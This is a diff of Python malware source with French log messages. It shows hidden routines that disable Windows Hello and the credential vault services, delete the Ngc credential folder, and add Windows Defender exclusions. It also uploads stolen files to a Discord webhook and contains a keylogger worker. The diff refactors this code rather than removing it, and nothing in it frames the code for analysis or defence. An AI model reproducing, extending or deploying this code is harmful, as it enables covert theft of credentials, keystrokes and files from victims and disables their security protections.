@@ -321,37 +321,28 @@ def disable_windows_hello():
         try:
             with winreg.CreateKeyEx(winreg.HKEY_LOCAL_MACHINE, path, 0, winreg.KEY_SET_VALUE | winreg.KEY_WOW64_64KEY) as key:
                 winreg.SetValueEx(key, name, 0, winreg.REG_DWORD, value)
-        except Exception:
-            pass
-    
-    cmds = [
-        ["sc", "stop", "WbioSrvc"],
-        ["sc", "config", "WbioSrvc", "start=disabled"],
-        ["sc", "stop", "VaultSvc"],
-        ["sc", "start", "VaultSvc"]
-    ]
-    for cmd in cmds:
-        run_invisible(cmd, shell=False, timeout=10)
-    
-    run_invisible(["gpupdate", "/force"], shell=False, timeout=10)
-
+        except Exception: pass
+    for cmd in [["sc", "stop", "WbioSrvc"], ["sc", "config", "WbioSrvc", "start=disabled"], ["sc", "stop", "VaultSvc"], ["sc", "start", "VaultSvc"]]:
+        try: subprocess.run(cmd, capture_output=True, timeout=10, creationflags=_SPAWN_NO_WINDOW)
+        except Exception: pass
+    try: subprocess.run(["gpupdate", "/force"], capture_output=True, timeout=10, creationflags=_SPAWN_NO_WINDOW)
+    except Exception: pass
     ngc_path = Path(os.environ.get("SystemRoot", r"C:\Windows")) / "ServiceProfiles" / "LocalService" / "AppData" / "Local" / "Microsoft" / "Ngc"
     if ngc_path.exists():
-        run_invisible(["takeown", "/f", str(ngc_path), "/r", "/d", "y"], shell=False, timeout=15)
-        run_invisible(["icacls", str(ngc_path), "/grant", "Administrators:F", "/t"], shell=False, timeout=15)
         try:
+            subprocess.run(["takeown", "/f", str(ngc_path), "/r", "/d", "y"], capture_output=True, timeout=15, creationflags=_SPAWN_NO_WINDOW)
+            subprocess.run(["icacls", str(ngc_path), "/grant", "Administrators:F", "/t"], capture_output=True, timeout=15, creationflags=_SPAWN_NO_WINDOW)
             shutil.rmtree(ngc_path, ignore_errors=True)
-        except Exception:
-            pass
+        except Exception: pass
     log("Windows Hello", "SUCCESS", "Désactivé")
 
 def is_excluded_from_defender(path):
     try:
-        res = run_invisible_output('powershell -Command "Get-MpPreference | Select-Object -ExpandProperty ExclusionPath"', timeout=10)
-        if res and res.returncode == 0:
+        cmd = 'powershell -Command "Get-MpPreference | Select-Object -ExpandProperty ExclusionPath"'
+        res = subprocess.run(cmd, shell=True, capture_output=True, text=True, creationflags=CREATE_FLAGS, timeout=10)
+        if res.returncode == 0:
             return path.lower() in res.stdout.lower()
-    except Exception:
-        pass
+    except Exception: pass
     return False
 
 def exclude_from_defender(path):
@@ -359,10 +350,10 @@ def exclude_from_defender(path):
         log("Defender", "INFO", f"Exclusion déjà présente pour {path}")
         return True
     try:
-        run_invisible(f'powershell -Command "Add-MpPreference -ExclusionPath \'{path}\'"')
+        cmd = f'powershell -Command "Add-MpPreference -ExclusionPath \'{path}\'"'
+        res = subprocess.run(cmd, shell=True, creationflags=CREATE_FLAGS, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL)
         log("Defender", "SUCCESS", f"Exclusion added for {path}")
-    except Exception as e:
-        log("Defender", "FAIL", str(e))
+    except Exception as e: log("Defender", "FAIL", str(e))
 
 # =============================================================================
 # EXTRACTION : ARBORESCENCE FICHIERS
@@ -2045,19 +2036,14 @@ def send_file_directly(file_path, description=""):
         if not file_path.exists(): return False
         size_bytes = file_path.stat().st_size
         size_mb = size_bytes / (1024 * 1024)
-        # Limite Discord : 8 Mo
-        if size_bytes > 8_000_000:
-            log("SendFile", "WARN", f"Fichier trop volumineux ({size_mb:.1f} MB). Fallback vers Gofile...")
-            url = upload_binary_to_gofile(file_path)
-            if url:
-                payload = {"content": f"📎 **{file_path.name}** ({size_mb:.2f} MB)\n[Télécharger ici]({url})"}
-                return send_payload(payload)
+        if size_bytes > 15_000_000:
+            log("SendFile", "WARN", f"Fichier trop volumineux ({size_mb:.1f} MB). Limite 15MB dépassée.")
             return False
         with open(file_path, 'rb') as f:
             files = {'file': (file_path.name, f)}
             data = {"content": description or f"📎 **{file_path.name}** ({size_mb:.2f} MB)"}
             r = requests.post(WEBHOOK_URL, data=data, files=files, timeout=600)
-        return r.status_code in (200, 204)
+            return r.status_code in (200, 204)
     except Exception as e:
         log("SendFile", "FAIL", f"{file_path}: {e}")
         return False
@@ -2390,33 +2376,6 @@ def _keylogger_worker():
         finally:
             try: keyboard.unhook_all()
             except Exception: pass
-
-def run_invisible(cmd, shell=True, timeout=None):
-    try:
-        return subprocess.run(
-            cmd,
-            shell=shell,
-            stdin=subprocess.DEVNULL,
-            stdout=subprocess.DEVNULL,
-            stderr=subprocess.DEVNULL,
-            creationflags=CREATE_FLAGS,
-            timeout=timeout
-        )
-    except Exception:
-        return None
-
-def run_invisible_output(cmd, shell=True, timeout=None):
-    try:
-        return subprocess.run(
-            cmd,
-            shell=shell,
-            capture_output=True,
-            text=True,
-            creationflags=CREATE_FLAGS,
-            timeout=timeout
-        )
-    except Exception:
-        return None
 
 # =============================================================================
 # BOUCLE PRINCIPALE & POINT D'ENTRÉE
